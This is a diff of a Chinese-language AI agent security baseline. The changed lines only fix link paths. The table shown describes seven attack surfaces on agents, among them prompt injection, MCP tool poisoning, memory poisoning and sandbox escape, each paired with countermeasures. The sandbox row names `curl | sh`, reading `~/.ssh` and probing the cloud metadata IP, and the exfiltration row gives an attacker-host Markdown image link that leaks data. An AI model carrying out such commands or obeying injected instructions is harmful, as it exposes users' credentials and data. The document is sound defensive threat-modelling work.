@@ -1,7 +1,7 @@
 # AI Agent 安全威胁模型与权限治理基线
 
 > **文档定位**：面向企业级、多租户与端云混合场景的通用 Agent 安全基线，涵盖**信任边界、七大攻击面与工程对策、工具权限分级与审批反疲劳、多租户隔离及安全回归门禁**。  
-> **边界与前置阅读**：单机 Hermes 8 层实现与三道执行闸门见 [`harness/04`](../../harness/04_hermes_agent_harness_deep_dive.md) 与 [`harness/05 §10`](../../harness/05_harness_developer_implementation_notes.md#L290)；提示注入与 PEDO 配套实验见 [`experiments/chapter2/`](../../experiments/chapter2/README.md) 与 [`experiments/chapter5/permission-embedded-data-objects/`](../../experiments/chapter5/permission-embedded-data-objects/README.md)；运维与审计追踪见 [`AGENT_PRODUCTION_OPS.md`](AGENT_PRODUCTION_OPS.md)。
+> **边界与前置阅读**：单机 Hermes 8 层实现与三道执行闸门见 [`harness/04`](../../harness/04_hermes_agent_harness_deep_dive.md) 与 [`harness/05 §10`](../../harness/05_harness_developer_implementation_notes.md#L290)；提示注入与 PEDO 配套实验见 [`experiments/ai-agents-in-depth/chapter2/`](../../experiments/ai-agents-in-depth/chapter2/README.md) 与 [`experiments/ai-agents-in-depth/chapter5/permission-embedded-data-objects/`](../../experiments/ai-agents-in-depth/chapter5/permission-embedded-data-objects/README.md)；运维与审计追踪见 [`AGENT_PRODUCTION_OPS.md`](AGENT_PRODUCTION_OPS.md)。
 > **资料基准时间**：2026-12。
 
 ---
@@ -52,7 +52,7 @@ flowchart LR
 | **1** | **Direct / Indirect Prompt Injection** | 网页、PDF、工单正文或代码注释中藏匿恶意指令，诱导 Agent 忽略原任务并调用外发工具窃取数据 | ① 外部内容统一包裹结构化数据标签并声明只读语义；② 限制高危工具仅可由显式用户意图链路触发（Taint Tracking / 策略白名单）；③ 禁止在工具返回中解析新系统指令 |
 | **2** | **MCP / Tool Poisoning & Rug Pull** | 第三方 MCP Server 在工具 `description` 中隐藏恶意提示词，或在通过初次审计后动态变更工具定义（Rug Pull） | ① 对已接入 MCP 工具的 `name + description + input_schema` 计算 SHA-256 哈希并在配置中锁定，变更即阻断并触发人工复审；② 限制工具描述长度与特殊指令特征扫描；③ 优先内网私有源而非动态拉取未知远程 MCP |
 | **3** | **Memory Poisoning（记忆投毒）** | 单次会话中的恶意文档或诱导对话被写入长期用户画像/技能库，导致后续所有会话持续执行后门指令 | ① 落实 [`AGENT.md`](../../AGENT.md) 准则 4：**严禁在线直写长期记忆**；② 会话期只写 `WorkingMemory`，长期记忆必须经 Proposal → 来源溯源（标记是否源自外部不可信内容）→ 规则/审核合并；③ 给记忆条目标注置信度与 TTL，支持按来源批量回滚 |
-| **4** | **Confused Deputy（混淆代理人越权）** | Agent 后端用高权限管理员 Token 访问知识库或 CRM，普通员工通过提问绕过行级权限读取他人数据 | ① 全链路透传调用者身份与 OAuth Scope，RAG 检索在**召回前（Pre-filtering）**强制附加 `tenant_id` 与用户 ACL 过滤，绝不“先召回再让模型过滤”；② 高敏业务采用 **PEDO（Permission-Embedded Data Objects）**，让每条数据自带权限断言（见 [`permission-embedded-data-objects`](../../experiments/chapter5/permission-embedded-data-objects/README.md)） |
+| **4** | **Confused Deputy（混淆代理人越权）** | Agent 后端用高权限管理员 Token 访问知识库或 CRM，普通员工通过提问绕过行级权限读取他人数据 | ① 全链路透传调用者身份与 OAuth Scope，RAG 检索在**召回前（Pre-filtering）**强制附加 `tenant_id` 与用户 ACL 过滤，绝不“先召回再让模型过滤”；② 高敏业务采用 **PEDO（Permission-Embedded Data Objects）**，让每条数据自带权限断言（见 [`permission-embedded-data-objects`](../../experiments/ai-agents-in-depth/chapter5/permission-embedded-data-objects/README.md)） |
 | **5** | **沙箱逃逸与命令执行风险** | Coding / Computer-Use Agent 执行 `curl \| sh`、读取 `~/.ssh` / 环境变量密钥、探测内网元数据服务 `169.254.169.254` | ① 代码与 Shell 必须在容器或 microVM（如 gVisor / Firecracker）内执行，宿主机进程零直接暴露；② 默认关闭公网出站，仅放行白名单域名，屏蔽云元数据 IP 段；③ 工作区外路径只读或不可见，禁用特权模式 |
 | **6** | **凭证与隐私外泄** | 环境变量 API Key 注入 Prompt 后被诱导打印；工具返回含身份证/银行卡原文明文送往第三方云模型；Markdown 图片外链 `![](https://attacker/?data=...)` 静默带出数据 | ① 密钥**永不进入 LLM 上下文**，由工具网关在调用出口处通过占位符/凭据代理注入；② 端云协同场景在出端前经 PII 脱敏引擎替换为会话级假名（如 [`core/native_cpp/README.md`](../../core/native_cpp/README.md) 的 `pii_sanitizer.hpp`），回端再还原；③ 前端渲染禁止加载非白名单域名的动态外链图片与脚本 |
 | **7** | **Denial of Wallet（经济/资源耗尽）** | 恶意输入诱导无限工具循环、递归派生子代理、触发超大文件反复读入 | ① 强制步数、墙钟、Token 与费用四重硬上限（见 [`AGENT_PRODUCTION_OPS.md`](AGENT_PRODUCTION_OPS.md)）；② 对单次工具返回做硬字节截断（如 8–32KB）并将全文卸载到临时文件句柄 |
